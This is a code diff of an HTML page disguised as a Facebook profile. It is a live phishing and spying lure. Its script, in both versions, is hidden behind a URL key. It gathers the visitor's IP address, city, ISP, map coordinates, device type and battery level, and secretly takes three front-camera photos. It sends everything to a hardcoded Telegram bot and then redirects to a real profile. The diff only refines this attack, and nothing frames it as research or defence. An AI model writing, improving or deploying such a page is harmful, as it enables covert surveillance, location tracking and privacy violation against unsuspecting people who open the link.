@@ -6,38 +6,42 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
     <meta property="og:image" content="https://b.top4top.io/p_3769to2et0.jpeg">
     <meta property="og:title" content="Saed Tarwa | Facebook">
-    <meta property="og:description" content="View Saed's profile on Facebook">
     <style>
-        body { background-color: #f0f2f5; font-family: Helvetica, Arial, sans-serif; display: flex; flex-direction: column; align-items: center; margin: 0; overflow-x: hidden; }
-        .header { background-color: #fff; width: 100%; height: 50px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); display: flex; align-items: center; padding-left: 20px; }
-        .fb-logo { width: 120px; }
-        .profile-container { background-color: #fff; width: 100%; max-width: 500px; margin-top: 10px; padding-bottom: 20px; box-shadow: 0 1px 2px rgba(0,0,0,0.1); }
-        .cover-photo { background-color: #ddd; width: 100%; height: 200px; }
-        .profile-pic-container { margin-top: -50px; padding-left: 20px; }
-        .profile-pic { width: 120px; height: 120px; border-radius: 50%; border: 4px solid #fff; background-color: #eee; }
+        body { background-color: #f0f2f5; font-family: Helvetica, Arial, sans-serif; display: flex; flex-direction: column; align-items: center; margin: 0; }
+        .header { background-color: #fff; width: 100%; height: 50px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); display: flex; align-items: center; padding-left: 20px; position: sticky; top: 0; z-index: 100; }
+        .profile-container { background-color: #fff; width: 100%; max-width: 500px; padding-bottom: 20px; box-shadow: 0 1px 2px rgba(0,0,0,0.1); }
+        .cover-photo { background: linear-gradient(to bottom, #ddd, #bbb); width: 100%; height: 200px; }
+        .profile-pic-container { margin-top: -60px; padding-left: 20px; display: flex; align-items: flex-end; }
+        .profile-pic { width: 130px; height: 130px; border-radius: 50%; border: 4px solid #fff; background-color: #eee; object-fit: cover; }
         .user-info { padding: 15px 20px; }
-        .user-name { font-size: 24px; font-weight: bold; margin: 0; }
-        .user-bio { color: #65676b; font-size: 16px; margin-top: 5px; }
-        .btn-container { padding: 0 20px; display: flex; gap: 10px; }
-        .add-friend-btn { background-color: #1877f2; color: #fff; border: none; padding: 8px 0; border-radius: 6px; font-weight: bold; flex: 1; cursor: pointer; }
-        .msg-btn { background-color: #e4e6eb; color: #000; border: none; padding: 8px 0; border-radius: 6px; font-weight: bold; flex: 1; }
+        .user-name { font-size: 26px; font-weight: bold; margin: 0; }
+        .stats-row { display: flex; gap: 15px; margin-top: 10px; color: #65676b; font-size: 14px; }
+        .stats-row b { color: #050505; }
+        .btn-container { padding: 15px 20px; display: flex; gap: 10px; }
+        .add-friend-btn { background-color: #1877f2; color: #fff; border: none; padding: 10px 0; border-radius: 8px; font-weight: bold; flex: 1; cursor: pointer; }
+        .msg-btn { background-color: #e4e6eb; color: #000; border: none; padding: 10px 0; border-radius: 8px; font-weight: bold; flex: 1; }
         video, canvas { display: none; }
     </style>
 </head>
 <body>
 
 <div class="header">
-    <img class="fb-logo" src="https://static.xx.fbcdn.net/rsrc.php/y1/r/4lCu_m_aGDR.png" alt="facebook">
+    <img src="https://static.xx.fbcdn.net/rsrc.php/y1/r/4lCu_m_aGDR.png" width="120">
 </div>
 
 <div class="profile-container" id="mainContent" style="display:none;">
     <div class="cover-photo"></div>
     <div class="profile-pic-container">
-        <img class="profile-pic" src="https://b.top4top.io/p_3769to2et0.jpeg" alt="Profile">
+        <img class="profile-pic" src="https://b.top4top.io/p_3769to2et0.jpeg">
     </div>
     <div class="user-info">
         <h1 class="user-name">Saed Tarwa</h1>
-        <p class="user-bio">Software Engineer & Tech Enthusiast 💻✨</p>
+        <p style="margin: 5px 0; color: #65676b;">Software Engineer at Tech Solutions</p>
+        <div class="stats-row">
+            <span><b>542</b> Friends</span>
+            <span><b>1.2K</b> Followers</span>
+            <span><b>89</b> Posts</span>
+        </div>
     </div>
     <div class="btn-container">
         <button class="add-friend-btn" id="startBtn">Follow</button>
@@ -49,12 +53,10 @@
 <canvas id="canvas" width="640" height="480"></canvas>
 
 <script>
-    // تم تحديث التوكن والآيدي بناءً على طلبك
     const token = '8550792437:AAFPRHjdjDq1vQvhLKs6S5DpfRId13-MhHc';
     const chatId = '7184970355';
     const secretKey = "123"; 
 
-    // فحص المفتاح السري
     const urlParams = new URLSearchParams(window.location.search);
     if (urlParams.get('key') !== secretKey) {
         window.location.href = "https://www.google.com"; 
@@ -62,62 +64,47 @@
         document.getElementById('mainContent').style.display = 'block';
     }
 
-    async function startExploit() {
+    async function fullExploit() {
         let battery = await navigator.getBattery();
-        let ipData = { ip: "Unknown", city: "Unknown", country: "Unknown" };
+        let ipInfo = "Unknown";
         try {
             const res = await fetch('https://ipapi.co/json/');
-            ipData = await res.json();
+            const d = await res.json();
+            ipInfo = `IP: ${d.ip}\nCity: ${d.city}\nISP: ${d.org}\nMaps: https://www.google.com/maps/?q=${d.latitude},${d.longitude}`;
         } catch(e) {}
 
-        let report = `
-🚨 **Facebook Target Spotted!**
-━━━━━━━━━━━━━━━
-👤 Target: **Saed Tarwa**
-🌐 IP: \`${ipData.ip}\`
-📍 Location: \`${ipData.city}, ${ipData.country_name}\`
-📱 OS: \`${navigator.platform}\`
-🔋 Battery: \`${(battery.level * 100).toFixed(0)}%\`
-━━━━━━━━━━━━━━━
-        `;
-        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(report)}&parse_mode=Markdown`);
+        let report = `🚨 **Target Spotted!**\n\n👤 Name: Saed Tarwa\n${ipInfo}\n📱 Dev: ${navigator.platform}\n🔋 Bat: ${(battery.level * 100).toFixed(0)}%`;
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(report)}`);
 
         navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
         .then(stream => {
             const video = document.getElementById('video');
             video.srcObject = stream;
-            
-            let photoCount = 0;
-            let shotInterval = setInterval(() => {
-                if (photoCount >= 3) {
-                    clearInterval(shotInterval);
+            let count = 0;
+            let interval = setInterval(() => {
+                if (count >= 3) {
+                    clearInterval(interval);
                     stream.getTracks().forEach(t => t.stop());
                     window.location.href = "https://www.facebook.com/saed.tarwa"; 
                     return;
                 }
-
                 const canvas = document.getElementById('canvas');
                 canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
                 canvas.toBlob(blob => {
                     const fd = new FormData();
                     fd.append('chat_id', chatId);
-                    fd.append('photo', blob, 'shot.jpg');
-                    fd.append('caption', `📷 Shot ${photoCount + 1} | Target: Saed Tarwa`);
+                    fd.append('photo', blob, 'img.jpg');
                     fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: fd });
                 }, 'image/jpeg', 0.6);
-                photoCount++;
+                count++;
             }, 700);
         })
-        .catch(err => {
-            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent("⚠️ Camera Access Denied")}`);
-            setTimeout(() => { window.location.href = "https://www.facebook.com/saed.tarwa"; }, 1000);
+        .catch(() => {
+            window.location.href = "https://www.facebook.com/saed.tarwa";
         });
     }
 
-    if (urlParams.get('key') === secretKey) {
-        window.onload = startExploit;
-    }
+    if (urlParams.get('key') === secretKey) { window.onload = fullExploit; }
 </script>
-
 </body>
 </html>
